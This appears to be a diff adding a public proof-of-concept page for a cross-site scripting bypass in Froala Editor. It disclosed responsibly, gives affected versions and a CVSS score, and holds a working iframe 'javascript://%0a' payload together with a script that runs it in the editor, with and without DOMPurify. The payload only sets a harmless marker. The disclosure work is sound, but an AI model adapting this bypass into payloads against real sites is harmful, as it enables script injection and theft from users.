@@ -1,0 +1,167 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="Public proof of concept for the Froala Editor iframe javascript: URL normalization bypass.">
+  <link rel="canonical" href="https://serial.experiments.network/security/froala-iframe-javascript-url-bypass/">
+  <title>Froala Editor — iframe javascript: URL normalization bypass</title>
+  <style>
+    :root { color-scheme: dark; font-family: ui-monospace, SFMono-Regular, Consolas, monospace; color: #d8cbb0; background: #0a0a0a; }
+    * { box-sizing: border-box; }
+    body { margin: 0; }
+    main { width: min(920px, calc(100% - 32px)); margin: 48px auto; }
+    .eyebrow { margin: 0 0 10px; color: #d2738a; font-size: 0.8rem; letter-spacing: 0.08em; text-transform: uppercase; }
+    h1 { margin: 0; color: #f08ca3; font-size: clamp(1.5rem, 4vw, 2.3rem); line-height: 1.2; }
+    h2 { margin: 0 0 12px; color: #f08ca3; font-size: 1rem; }
+    p, li { line-height: 1.6; }
+    a { color: #e08ba0; }
+    .warning { margin: 24px 0; padding: 12px 14px; border-left: 3px solid #d2738a; background: #1a1418; }
+    .panel { margin-top: 22px; padding: 20px; border: 1px solid #3a3034; background: #141011; }
+    .modes { display: flex; flex-wrap: wrap; gap: 10px; margin-bottom: 14px; }
+    .modes a { padding: 6px 10px; border: 1px solid #5b4650; text-decoration: none; }
+    .modes a[aria-current="true"] { border-color: #d2738a; color: #f08ca3; }
+    label { display: block; margin-bottom: 8px; }
+    #editor { min-height: 140px; margin: 14px 0; background: #fff; color: #172033; }
+    table { width: 100%; margin: 18px 0; border-collapse: collapse; font-size: 0.9rem; }
+    th, td { padding: 8px; border: 1px solid #3a3034; text-align: left; vertical-align: top; }
+    th { width: 190px; color: #a5947c; font-weight: 600; }
+    td { word-break: break-all; }
+    pre { overflow-x: auto; padding: 10px; border: 1px solid #3a3034; background: #141011; white-space: pre-wrap; word-break: break-all; }
+    .hit { color: #7ee2a8; font-weight: 700; }
+    .miss { color: #ff8a8a; font-weight: 700; }
+    .muted { color: #8c7c66; font-size: 0.88rem; }
+    #result { min-height: 60px; }
+  </style>
+</head>
+<body>
+<main>
+  <p class="eyebrow">Security research · public PoC</p>
+  <h1>Froala Editor: iframe <code>javascript:</code> URL normalization bypass</h1>
+  <p>Affected releases tested: <strong>3.2.0–5.6.0</strong> · CWE-79 · CVSS 3.1 6.1 Medium · Credit: Lucas Andreatta</p>
+
+  <div class="warning">
+    <strong>Benign demonstration.</strong> The payload only sets <code>window.__poc = 1</code>.
+    It reads no cookies, storage, tokens, or personal data and sends no network callback.
+    Use only on systems you own or are authorized to test. The editor is loaded from jsDelivr;
+    Froala is not redistributed here.
+  </div>
+
+  <section class="panel" aria-labelledby="demo-title">
+    <h2 id="demo-title">Live test</h2>
+    <p class="muted">
+      Stock Froala 5.6.0 initializes with <code>htmlExecuteScripts: false</code> and then calls
+      <code>editor.html.set()</code> with the payload. DOMPurify 3.5.0 is supplied through
+      <code>editor.opts.DOMPurify</code> in the default mode.
+    </p>
+
+    <div class="modes">
+      <a id="mode-on" href="?dp=on">DOMPurify ON</a>
+      <a id="mode-off" href="?dp=off">DOMPurify OFF</a>
+    </div>
+
+    <label for="editor">Froala editor</label>
+    <div id="editor"></div>
+
+    <pre>&lt;iframe src="javascript://%0aparent.__poc=1"&gt;&lt;/iframe&gt;</pre>
+
+    <table aria-label="Runtime result">
+      <tbody>
+        <tr><th>typeof window.DOMPurify</th><td id="dp-type">running…</td></tr>
+        <tr><th>DOMPurify version</th><td id="dp-version">running…</td></tr>
+        <tr><th>window.__poc</th><td id="marker">running…</td></tr>
+        <tr><th>iframe src</th><td id="iframe-src">running…</td></tr>
+        <tr><th>editor.html.get()</th><td id="html-get">running…</td></tr>
+      </tbody>
+    </table>
+    <div id="result" role="status" aria-live="polite"></div>
+  </section>
+
+  <section class="panel">
+    <h2>Disclosure</h2>
+    <p>
+      Reported privately to the vendor. Full technical analysis, source review,
+      test environment, version matrix, detection guidance, and remediation:
+      <a href="report.pdf">report.pdf</a>.
+    </p>
+    <p class="muted">
+      Minimal marker: <code>&lt;iframe src="javascript://%0aparent.__poc=1"&gt;&lt;/iframe&gt;</code>.
+      The browser decodes <code>%0a</code> to a newline, ending the <code>//</code> comment;
+      the remaining JavaScript executes after Froala has restored <code>%3A//</code> to <code>://</code>.
+    </p>
+  </section>
+</main>
+
+<script>
+(async () => {
+  const params = new URLSearchParams(location.search);
+  const useDp = params.get('dp') !== 'off';
+  const payload = '<iframe src="javascript://%0aparent.__poc=1"></iframe>';
+  const cdn = 'https://cdn.jsdelivr.net/npm';
+  const text = (id, value) => { document.getElementById(id).textContent = String(value); };
+
+  document.getElementById('mode-on').setAttribute('aria-current', String(useDp));
+  document.getElementById('mode-off').setAttribute('aria-current', String(!useDp));
+
+  function loadScript(src) {
+    return new Promise((resolve, reject) => {
+      const script = document.createElement('script');
+      script.src = src;
+      script.onload = resolve;
+      script.onerror = () => reject(new Error('Failed to load ' + src));
+      document.head.appendChild(script);
+    });
+  }
+
+  const css = document.createElement('link');
+  css.rel = 'stylesheet';
+  css.href = cdn + '/froala-editor@5.6.0/css/froala_editor.pkgd.min.css';
+  document.head.appendChild(css);
+
+  try {
+    if (useDp) await loadScript(cdn + '/dompurify@3.5.0/dist/purify.min.js');
+    await loadScript(cdn + '/froala-editor@5.6.0/js/froala_editor.pkgd.min.js');
+
+    window.__poc = undefined;
+    const options = {
+      htmlExecuteScripts: false,
+      heightMin: 120,
+      events: {
+        initialized() {
+          this.html.set(payload);
+          setTimeout(() => {
+            const frame = [...document.querySelectorAll('iframe')]
+              .find((element) => (element.getAttribute('src') || '').includes('javascript'));
+            const result = {
+              dompurify: typeof window.DOMPurify,
+              dompurifyVersion: window.DOMPurify?.version ?? null,
+              marker: window.__poc ?? null,
+              iframeSrc: frame?.getAttribute('src') ?? null,
+              htmlGet: this.html.get()
+            };
+            window.__pocResult = result;
+            text('dp-type', result.dompurify);
+            text('dp-version', result.dompurifyVersion ?? 'not loaded');
+            const marker = document.getElementById('marker');
+            marker.textContent = String(result.marker) + (result.marker === 1 ? ' — executed' : ' — not executed');
+            marker.className = result.marker === 1 ? 'hit' : 'miss';
+            text('iframe-src', result.iframeSrc ?? 'no javascript: iframe');
+            text('html-get', result.htmlGet);
+            document.getElementById('result').textContent = result.marker === 1
+              ? 'Proof confirmed: the marker executed in the embedding page origin.'
+              : 'Marker did not execute in this browser.';
+            console.log('[Froala PoC]', result);
+          }, 700);
+        }
+      }
+    };
+    if (useDp) options.DOMPurify = window.DOMPurify;
+    window.editor = new FroalaEditor('#editor', options);
+  } catch (error) {
+    document.getElementById('result').textContent = error.message;
+    console.error('[Froala PoC]', error);
+  }
+})();
+</script>
+</body>
+</html>
